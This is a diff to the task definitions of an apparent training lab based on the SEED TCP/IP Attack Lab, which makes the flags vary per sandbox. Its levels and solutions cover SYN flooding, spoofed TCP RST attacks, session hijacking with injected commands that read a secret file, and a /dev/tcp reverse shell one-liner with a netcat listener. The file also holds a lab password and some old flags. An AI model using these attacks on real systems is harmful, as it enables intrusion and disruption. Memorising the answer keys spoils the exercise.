@@ -39,10 +39,10 @@
       "order": 2,
       "estimated_duration": 3,
       "minimal_possible_solve_time": null,
-      "answer": "2323",
-      "answer_variable_name": null,
-      "content": "Before attacking anything, you need to know what is actually out there. Your `attacker` machine sits on the `10.1.26.0/24` network together with `server` and `client`, but you don't know their exact IP addresses or which services they run yet.\n\nScan the subnet and identify:\n* the `server` machine (it will be running SSH, a telnet service, and a small custom TCP service),\n* the `client` machine (it mostly just talks outbound to the server).\n\n**Note:** the telnet service in this sandbox is **not** on its usual port - this is deliberate so you cannot just reuse the SEED Labs PDF's default assumptions. You need to actually scan for it.\n\nThe flag is the port number the telnet service is listening on.",
-      "solution": "```\nseed@attacker:~$ nmap -sV 10.1.26.0/24\n...\nNmap scan report for 10.1.26.9 (server)\nPORT     STATE SERVICE\n22/tcp   open  ssh\n2323/tcp open  telnet\n9091/tcp open  xmp-one?\n...\n```\nThe telnet service is on TCP port **2323**.",
+      "answer": null,
+      "answer_variable_name": "telnet_port",
+      "content": "Before attacking anything, you need to know what is actually out there. Your `attacker` machine sits on the `10.1.26.0/24` network together with `server` and `client`, but you don't know their exact IP addresses or which services they run yet.\n\nScan the subnet and identify:\n* the `server` machine (it will be running SSH, a telnet service, and a small custom TCP service),\n* the `client` machine (it mostly just talks outbound to the server).\n\n**Note:** the telnet service in this sandbox is **not** on its usual port, and the port is different for every sandbox - this is deliberate so you cannot just reuse the SEED Labs PDF's default assumptions, or another student's answer. You need to actually scan for it.\n\nThe flag is the port number the telnet service is listening on.",
+      "solution": "```\nseed@attacker:~$ nmap -sV 10.1.26.0/24\n...\nNmap scan report for 10.1.26.9 (server)\nPORT     STATE SERVICE\n22/tcp   open  ssh\n<telnet_port>/tcp open  telnet\n<radio_stream_port>/tcp open  xmp-one?\n...\n```\nThe telnet service's port number (the `<telnet_port>` above) is the flag.",
       "solution_penalized": true,
       "hints": [
         {
@@ -61,7 +61,7 @@
       "incorrect_answer_limit": 10,
       "attachments": [],
       "max_score": 2,
-      "variant_answers": false,
+      "variant_answers": true,
       "reference_solution": [
         {
           "state_name": "lan_scanned",
@@ -82,10 +82,10 @@
       "order": 3,
       "estimated_duration": 3,
       "minimal_possible_solve_time": null,
-      "answer": "8",
-      "answer_variable_name": null,
-      "content": "Your mentor has set you up with a diagnostic account on the server, `seedlab` / `Att@ckTCP25`, so you can check server-side state after each attack (exactly the way the lab asks you to compare `netstat -na` before and after an attack).\n\nSSH into the server (`10.1.26.9`) with that account and check the size of the queue used for half-opened TCP connections, i.e. the setting the SEED Labs PDF describes in Task 1:\n```\nsudo sysctl -q net.ipv4.tcp_max_syn_backlog\n```\n\nThe flag is the value returned. (Note: this sandbox only has Scapy available, not Netwox, and Scapy sends packets much slower - the backlog here is intentionally small so the next level's flood is actually achievable.)",
-      "solution": "```\nseed@attacker:~$ ssh seedlab@10.1.26.9\nseedlab@10.1.26.9's password: Att@ckTCP25\n\nseedlab@server:~$ sudo sysctl -q net.ipv4.tcp_max_syn_backlog\nnet.ipv4.tcp_max_syn_backlog = 8\n```",
+      "answer": null,
+      "answer_variable_name": "syn_backlog",
+      "content": "Your mentor has set you up with a diagnostic account on the server, `seedlab` / `Att@ckTCP25`, so you can check server-side state after each attack (exactly the way the lab asks you to compare `netstat -na` before and after an attack).\n\nSSH into the server (`10.1.26.9`) with that account and check the size of the queue used for half-opened TCP connections, i.e. the setting the SEED Labs PDF describes in Task 1:\n```\nsudo sysctl -q net.ipv4.tcp_max_syn_backlog\n```\nThe flag is the value returned - it is different for every sandbox. (Note: this sandbox only has Scapy available, not Netwox, and Scapy sends packets much slower - the backlog here is intentionally small so the next level's flood is actually achievable.)",
+      "solution": "```\nseed@attacker:~$ ssh seedlab@10.1.26.9\nseedlab@10.1.26.9's password: Att@ckTCP25\n\nseedlab@server:~$ sudo sysctl -q net.ipv4.tcp_max_syn_backlog\nnet.ipv4.tcp_max_syn_backlog = <syn_backlog>\n```\nThe flag is the number after the `=` - it is specific to this sandbox.",
       "solution_penalized": true,
       "hints": [
         {
@@ -98,7 +98,7 @@
       "incorrect_answer_limit": 10,
       "attachments": [],
       "max_score": 1.5,
-      "variant_answers": false,
+      "variant_answers": true,
       "reference_solution": [
         {
           "state_name": "ssh_diag_access",
@@ -123,13 +123,13 @@
       "minimal_possible_solve_time": null,
       "answer": "timeout",
       "answer_variable_name": null,
-      "content": "Read Task 1 (\"SYN Flooding Attack\") of the attached SEED Labs TCP/IP Attack Lab PDF. This sandbox only has **Scapy** available (no Netwox) - a skeleton script is already on your `attacker` machine at `/home/seed/scripts/synflood_skeleton.py`. Fill in the two `@@@@` values (the server's IP and the telnet port you found during recon) and run it with `sudo python3`.\n\nWhile the flood is running, SSH into the server with the `seedlab` account and watch the half-open connection queue fill up:\n```\nwatch -n1 'ss -tn state syn-recv | wc -l'\n```\n\nOnce it stabilizes at the backlog limit you found in the previous level, open a **brand-new, third** terminal on `attacker` and try a completely normal connection:\n```\ntelnet 10.1.26.9 2323\n```\n\nThe flag is the one word that best describes what this new, legitimate connection attempt does.",
-      "solution": "```\nseed@attacker:~$ sudo python3 /home/seed/scripts/synflood_skeleton.py\nSent 2000 spoofed SYN packets to 10.1.26.9:2323\n\n# second terminal, via ssh to the server:\nseedlab@server:~$ watch -n1 'ss -tn state syn-recv | wc -l'\n8\n\n# third terminal, on attacker, a normal connection attempt:\nseed@attacker:~$ telnet 10.1.26.9 2323\nTrying 10.1.26.9...\n(hangs - no SYN-ACK ever comes back, because the backlog queue is full)\n```\nThe new connection attempt times out: the kernel has no free slot left in the half-open connection queue to answer it.",
+      "content": "Read Task 1 (\"SYN Flooding Attack\") of the attached SEED Labs TCP/IP Attack Lab PDF. This sandbox only has **Scapy** available (no Netwox) - a skeleton script is already on your `attacker` machine at `/home/seed/scripts/synflood_skeleton.py`. Fill in the two `@@@@` values (the server's IP and the telnet port you found during recon) and run it with `sudo python3`.\n\nThe script already spoofs a different forged source address for every SYN it sends (addresses that belong to no real machine in this sandbox) - this is not optional: if the SYNs came from the attacker's own address, the attacker's own kernel would see the server's unsolicited SYN-ACK replies and immediately RST them, undoing the flood as fast as it fills the queue.\n\nWhile the flood is running, SSH into the server with the `seedlab` account and watch the half-open connection queue fill up:\n```\nwatch -n1 'ss -tn state syn-recv | wc -l'\n```\nOnce it stabilizes at the backlog limit you found in the previous level, open a **brand-new, third** terminal on `attacker` and try a completely normal connection to the telnet port you found during recon, e.g.:\n```\ntelnet 10.1.26.9 <telnet_port>\n```\nThe flag is the one word that best describes what this new, legitimate connection attempt does.",
+      "solution": "```\nseed@attacker:~$ sudo python3 /home/seed/scripts/synflood_skeleton.py\nSent 2000 spoofed SYN packets to 10.1.26.9:<telnet_port>\n\n# second terminal, via ssh to the server:\nseedlab@server:~$ watch -n1 'ss -tn state syn-recv | wc -l'\n<syn_backlog>\n\n# third terminal, on attacker, a normal connection attempt:\nseed@attacker:~$ telnet 10.1.26.9 <telnet_port>\nTrying 10.1.26.9...\n(hangs - no SYN-ACK ever comes back, because the backlog queue is full)\n```\nThe new connection attempt times out: the kernel has no free slot left in the half-open connection queue to answer it.",
       "solution_penalized": true,
       "hints": [
         {
           "title": "The script needs your own recon values",
-          "content": "Open `/home/seed/scripts/synflood_skeleton.py` and replace `DST_IP` and `DST_PORT` with the server's IP and the telnet port you found with nmap - they are not filled in for you.",
+          "content": "Open `/home/seed/scripts/synflood_skeleton.py` and replace `DST_IP` and `DST_PORT` with the server's IP and the telnet port you found with nmap - they are not filled in for you. The source-address spoofing is already done for you in the script - you don't need to touch it.",
           "hint_penalty": 1,
           "order": 0
         },
@@ -216,10 +216,10 @@
       "order": 6,
       "estimated_duration": 4,
       "minimal_possible_solve_time": null,
-      "answer": "10.1.26.9:2323",
-      "answer_variable_name": null,
-      "content": "The `client` machine keeps a live telnet session open to the server's telnet service the whole time (it reconnects automatically, so you cannot \"use up\" it). Read Task 2 of the attached PDF (\"TCP RST Attacks on telnet and ssh Connections\"). This sandbox only has **Scapy** available - a skeleton script is on your `attacker` machine at `/home/seed/scripts/rst_attack_skeleton.py`.\n\nFill in `TARGET_PORT` with the telnet port you found during recon, then run it. It sniffs one live packet of the session to learn the correct sequence/ack numbers and ports, then sends a spoofed RST. You should observe (e.g. via `tcpdump -i eth0 port 2323`) the connection reset, immediately followed by the client's automatic reconnect.\n\nThe flag is the exact destination you targeted, in `ip:port` format.",
-      "solution": "```\nseed@attacker:~$ sudo python3 /home/seed/scripts/rst_attack_skeleton.py\nSniffing one packet on port 2323 to learn seq/ack/ports...\nRST sent. The connection should now be torn down.\n```\nWatching `tcpdump -i eth0 port 2323` while this runs shows the existing telnet TCP stream terminating right after the spoofed RST, after which the client machine immediately opens a brand-new connection. The destination you targeted is `10.1.26.9:2323`.",
+      "answer": null,
+      "answer_variable_name": "telnet_port",
+      "content": "The `client` machine keeps a live telnet session open to the server's telnet service the whole time (it reconnects automatically, so you cannot \"use up\" it). Read Task 2 of the attached PDF (\"TCP RST Attacks on telnet and ssh Connections\"). This sandbox only has **Scapy** available - a skeleton script is on your `attacker` machine at `/home/seed/scripts/rst_attack_skeleton.py`.\n\nFill in `TARGET_PORT` with the telnet port you found during recon, then run it. It sniffs one live packet of the session to learn the correct sequence/ack numbers and ports, then sends a spoofed RST. You should observe (e.g. via `tcpdump -i eth0 port <telnet_port>`) the connection reset, immediately followed by the client's automatic reconnect.\n\nThe flag is the exact port number you targeted.",
+      "solution": "```\nseed@attacker:~$ sudo python3 /home/seed/scripts/rst_attack_skeleton.py\nSniffing one packet on port <telnet_port> to learn seq/ack/ports...\nRST sent. The connection should now be torn down.\n```\nWatching `tcpdump -i eth0 port <telnet_port>` while this runs shows the existing telnet TCP stream terminating right after the spoofed RST, after which the client machine immediately opens a brand-new connection. The port you targeted is the flag.",
       "solution_penalized": true,
       "hints": [
         {
@@ -238,7 +238,7 @@
       "incorrect_answer_limit": 10,
       "attachments": [],
       "max_score": 2.5,
-      "variant_answers": false,
+      "variant_answers": true,
       "reference_solution": [
         {
           "state_name": "rst_telnet_done",
@@ -261,9 +261,9 @@
       "order": 7,
       "estimated_duration": 3,
       "minimal_possible_solve_time": null,
-      "answer": "10.1.26.9:22",
+      "answer": "22",
       "answer_variable_name": null,
-      "content": "The `client` machine also keeps a persistent SSH session open to the server. Repeat the TCP RST attack (same `/home/seed/scripts/rst_attack_skeleton.py` script), this time against that SSH connection (port 22), and observe that it breaks exactly the same way as the unencrypted telnet session did - TCP RST attacks exploit TCP itself, not the application layer, so encryption gives no protection against them.\n\nThe flag is the exact destination you targeted, in `ip:port` format.",
+      "content": "The `client` machine also keeps a persistent SSH session open to the server. Repeat the TCP RST attack (same `/home/seed/scripts/rst_attack_skeleton.py` script), this time against that SSH connection (the standard SSH port), and observe that it breaks exactly the same way as the unencrypted telnet session did - TCP RST attacks exploit TCP itself, not the application layer, so encryption gives no protection against them.\n\nThe flag is the port number you targeted.",
       "solution": "```\nseed@attacker:~$ sudo python3 /home/seed/scripts/rst_attack_skeleton.py\n```\n(with `TARGET_PORT = 22`) The SSH session drops with a `Connection reset by peer` / `kex_exchange_identification` style error on the client side, even though the attacker never saw any of the encrypted SSH payload. The destination you targeted is `10.1.26.9:22`.",
       "solution_penalized": true,
       "hints": [
@@ -300,15 +300,15 @@
       "order": 8,
       "estimated_duration": 3,
       "minimal_possible_solve_time": null,
-      "answer": "10.1.26.9:9091",
-      "answer_variable_name": null,
-      "content": "Finally, read Task 3 of the attached PDF (\"TCP RST Attacks on Video Streaming Applications\"). In this sandbox, the server runs a small always-on streaming service instead of a real video site (you already saw it in your nmap scan from the first level), and `client` keeps a permanent connection open to it, just like a user watching a stream.\n\nDisrupt that streaming connection the same way as before.\n\nThe flag is the exact destination you targeted, in `ip:port` format.",
-      "solution": "```\nseed@attacker:~$ sudo python3 /home/seed/scripts/rst_attack_skeleton.py\n```\n(with `TARGET_PORT = 9091`) The streaming client's output stops abruptly mid-line and then a brand-new connection starts, exactly like a viewer whose video playback gets interrupted and reloads. The destination you targeted is `10.1.26.9:9091`.",
+      "answer": null,
+      "answer_variable_name": "radio_stream_port",
+      "content": "Finally, read Task 3 of the attached PDF (\"TCP RST Attacks on Video Streaming Applications\"). In this sandbox, the server runs a small always-on streaming service instead of a real video site (you already saw it in your nmap scan from the first level), and `client` keeps a permanent connection open to it, just like a user watching a stream.\n\nDisrupt that streaming connection the same way as before.\n\nThe flag is the exact port number you targeted.",
+      "solution": "```\nseed@attacker:~$ sudo python3 /home/seed/scripts/rst_attack_skeleton.py\n```\n(with `TARGET_PORT` set to the streaming service's port from your nmap scan) The streaming client's output stops abruptly mid-line and then a brand-new connection starts, exactly like a viewer whose video playback gets interrupted and reloads. The port you targeted is the flag.",
       "solution_penalized": true,
       "hints": [
         {
           "title": "Which port is the streaming service on?",
-          "content": "It was in your very first nmap scan of the server, alongside ssh and telnet (it is **9091**).",
+          "content": "It was in your very first nmap scan of the server, alongside ssh and telnet - the third open port, next to the other two.",
           "hint_penalty": 0.5,
           "order": 0
         }
@@ -316,7 +316,7 @@
       "incorrect_answer_limit": 10,
       "attachments": [],
       "max_score": 1.5,
-      "variant_answers": false,
+      "variant_answers": true,
       "reference_solution": [
         {
           "state_name": "rst_stream_done",
@@ -339,10 +339,10 @@
       "order": 9,
       "estimated_duration": 6,
       "minimal_possible_solve_time": null,
-      "answer": "TCPHIJACK-9f41",
-      "answer_variable_name": null,
-      "content": "Breaking a connection is noisy and easy to notice. Read Task 4 of the attached PDF (\"TCP Session Hijacking\"): instead of resetting the telnet session, you will inject a command into it while leaving it alive, exactly as a real attacker would to plant a backdoor unnoticed.\n\nA skeleton script is on your `attacker` machine at `/home/seed/scripts/hijack_skeleton.py`. Steps:\n1. Fill in `TELNET_PORT` with the port you found during recon.\n2. Fill in the injected command (the `@@@@` next to `data =`) with:\n```\necho TCPHIJACK-9f41 > /tmp/hijack_proof.txt\n```\n3. Run the script. It sniffs one in-flight packet to read the session's current sequence/ack numbers and source port, then injects your command without resetting the connection.\n4. Confirm the injection worked by SSHing into the server with the `seedlab` diagnostic account and reading `/tmp/hijack_proof.txt`.\n\nThe flag is the exact string that gets written into `/tmp/hijack_proof.txt`.",
-      "solution": "```\nseed@attacker:~$ sudo python3 /home/seed/scripts/hijack_skeleton.py\nSniffing one in-flight packet on port 2323...\nInjected. Confirm over SSH whether the command actually ran on the server.\n\nseed@attacker:~$ ssh seedlab@10.1.26.9\nseedlab@server:~$ cat /tmp/hijack_proof.txt\nTCPHIJACK-9f41\n```",
+      "answer": null,
+      "answer_variable_name": "flag_hijack",
+      "content": "Breaking a connection is noisy and easy to notice. Read Task 4 of the attached PDF (\"TCP Session Hijacking\"): instead of resetting the telnet session, you will inject a command into it while leaving it alive, exactly as a real attacker would to plant a backdoor unnoticed.\n\nThe `victim` account (the one the hijacked telnet session belongs to) has a hidden file in its home directory, different for every sandbox, that you do not know the content of in advance.\n\nA skeleton script is on your `attacker` machine at `/home/seed/scripts/hijack_skeleton.py`. Steps:\n1. Fill in `TELNET_PORT` with the port you found during recon.\n2. Fill in the injected command (the `@@@@` next to `data =`) so it finds the hidden file and copies its content into a proof file, e.g.:\n```\nls -la ~ > /tmp/hijack_proof.txt; cat ~/.hijack_secret >> /tmp/hijack_proof.txt\n```\n(or inject two separate commands, one to list the home directory and find the hidden file's exact name, then a second one to read it, once your first in-flight packet's sequence numbers have advanced).\n3. Run the script. It sniffs one in-flight packet to read the session's current sequence/ack numbers and source port, then injects your command without resetting the connection.\n4. Confirm the injection worked by SSHing into the server with the `seedlab` diagnostic account and reading `/tmp/hijack_proof.txt`.\n\nThe flag is the content of the hidden file.",
+      "solution": "```\nseed@attacker:~$ sudo python3 /home/seed/scripts/hijack_skeleton.py\nSniffing one in-flight packet on port <telnet_port>...\nInjected. Confirm over SSH whether the command actually ran on the server.\n\nseed@attacker:~$ ssh seedlab@10.1.26.9\nseedlab@server:~$ cat /tmp/hijack_proof.txt\n...\n.hijack_secret\n<flag_hijack>\n```\nThe hidden file's content (`<flag_hijack>` above) is specific to this sandbox and only appears once the telnet session has actually been hijacked - it is never written anywhere else.",
       "solution_penalized": true,
       "hints": [
         {
@@ -353,7 +353,7 @@
         },
         {
           "title": "What exact command do I need to inject?",
-          "content": "`echo TCPHIJACK-9f41 > /tmp/hijack_proof.txt` - this is the exact text that must reach the server as TCP payload (replace the `@@@@` after `data =` with it, keeping the quotes).",
+          "content": "Inject a command that reads the hidden file and appends it to the proof file, e.g. `cat ~/.hijack_secret >> /tmp/hijack_proof.txt` (replace the `@@@@` after `data =` with it, keeping the quotes). If you don't yet know the hidden file's exact name, inject `ls -la ~` first to find it.",
           "hint_penalty": 1.5,
           "order": 1
         }
@@ -361,7 +361,7 @@
       "incorrect_answer_limit": 10,
       "attachments": [],
       "max_score": 3.5,
-      "variant_answers": false,
+      "variant_answers": true,
       "reference_solution": [
         {
           "state_name": "session_hijacked",
@@ -384,10 +384,10 @@
       "order": 10,
       "estimated_duration": 5,
       "minimal_possible_solve_time": null,
-      "answer": "SEED-TCPLAB-FINAL-7e2b9c",
-      "answer_variable_name": null,
+      "answer": null,
+      "answer_variable_name": "flag_final",
       "content": "One injected command is fun, but a real attacker wants persistent, convenient access. Read Task 5 of the attached PDF (\"Creating Reverse Shell using TCP Session Hijacking\").\n\n1. On `attacker`, start a listener: `nc -lvp 4444`.\n2. Edit `/home/seed/scripts/hijack_skeleton.py` again (a *new* in-flight packet - your old sequence numbers are now stale) and replace the injected command with a reverse shell one-liner, e.g.:\n```\n/bin/bash -i > /dev/tcp/10.1.26.23/4444 0<&1 2>&1\n```\n3. Run the script. Once your listener catches the shell, you will be running as the `victim` account on the server (the same account the hijacked telnet session belongs to). Read its final flag file.\n\nThe flag is the content of `~/flag_final.txt` as read through your reverse shell.",
-      "solution": "```\nseed@attacker:~$ nc -lvp 4444\n\n# in a second terminal, after editing the injected command in hijack_skeleton.py:\nseed@attacker:~$ sudo python3 /home/seed/scripts/hijack_skeleton.py\n\n# back in the nc terminal:\nConnection from 10.1.26.9 received!\nvictim@server:~$ cat flag_final.txt\nSEED-TCPLAB-FINAL-7e2b9c\n```",
+      "solution": "```\nseed@attacker:~$ nc -lvp 4444\n\n# in a second terminal, after editing the injected command in hijack_skeleton.py:\nseed@attacker:~$ sudo python3 /home/seed/scripts/hijack_skeleton.py\n\n# back in the nc terminal:\nConnection from 10.1.26.9 received!\nvictim@server:~$ cat flag_final.txt\n<flag_final>\n```\nThe content of `flag_final.txt` (`<flag_final>` above) is specific to this sandbox.",
       "solution_penalized": true,
       "hints": [
         {
@@ -406,7 +406,7 @@
       "incorrect_answer_limit": 10,
       "attachments": [],
       "max_score": 2.5,
-      "variant_answers": false,
+      "variant_answers": true,
       "reference_solution": [
         {
           "state_name": "finish",
